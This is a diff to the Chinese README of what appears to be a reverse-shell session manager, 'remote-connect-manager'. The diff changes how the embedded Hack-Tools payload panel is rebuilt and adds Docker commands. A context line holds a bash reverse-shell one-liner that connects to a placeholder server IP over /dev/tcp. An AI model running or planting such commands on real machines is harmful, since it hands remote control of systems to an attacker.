@@ -287,7 +287,7 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 
 左侧边缘常驻一个抽屉，内置 [Hack-Tools](https://github.com/LasCC/Hack-Tools)（由 `hktdist` 打包，挂在 `/hktdist/`），方便在会话里随手抄 payload 与一行命令。
 
-`web/hktdist` 不是手工抄来的静态副本，而是上游项目的 webpack 编译产物，由 `scripts/hktdist.sh` 重新生成（解析版本 → 下 `codeload` tarball → `npm install --legacy-peer-deps` 并钉住 React/TypeScript 版本 → `npm run build` → 复制 `dist/`），上游 tag、commit、构建时间写进 `web/hktdist/.hktdist.json`。`./up.sh` 每次 `docker build` 前都会先跑一遍，Dockerfile 里也有独立的 Node 构建阶段，发布工作流会在编译二进制前按上游最新 release 重建 —— 发出去的版本不会带旧副本。
+`web/hktdist` 不是手工抄来的静态副本，而是上游项目的 webpack 编译产物，由 `scripts/hktdist.sh` 重新生成（解析版本 → 下 `codeload` tarball → `npm install --legacy-peer-deps` 并钉住 React/TypeScript 版本 → `npm run build` → 复制 `dist/`），上游 tag、commit、构建时间写进 `web/hktdist/.hktdist.json`。`./up.sh` 默认**不**重建它（直接用仓库里已有的产物，Dockerfile 也只用这份产物，不再拉 Node 镜像），需要更新时跑 `./up.sh --hkt`；发布工作流会在编译二进制前按上游最新 release 重建 —— 发出去的版本不会带旧副本。
 
 - 点左侧 `🛠` 标签（触屏也可从屏幕左边缘右滑）展开，`✕` 或 `Esc` 收起，再点一次标签切换。
 - iframe 懒加载：第一次展开前不请求任何资源；展开/收起状态记在 `localStorage`。
@@ -435,11 +435,21 @@ GOOS=windows GOARCH=amd64 CGO_ENABLED=0 GOFLAGS=-mod=vendor \
 
 ### Docker 构建
 
+日常改代码后一条命令重建并重启（不带参数即默认行为，不会动 `web/hktdist`）：
+
+```bash
+./up.sh                 # build 镜像 → compose down → compose up -d
+./up.sh --hkt           # 顺带把 Hack-Tools 同步到上游最新版并本地重建
+./up.sh --no-cache      # 镜像层不吃缓存
+```
+
+也可以直接构建：
+
 ```bash
 docker build -t remote-connect-manager:latest .
 ```
 
-多阶段构建：`golang` 镜像里离线编译出静态二进制，再拷进 `debian:bookworm-slim`，镜像内只保留可执行文件、`web/`、`payloads/` 与启动脚本。
+多阶段构建：`golang` 镜像里离线编译出静态二进制，再拷进 `debian:bookworm-slim`，镜像内只保留可执行文件、`web/`、`payloads/` 与启动脚本；Hack-Tools 前端直接用仓库里的 `web/hktdist`，构建阶段不联网。
 
 #### 打 tag 与推送镜像
 
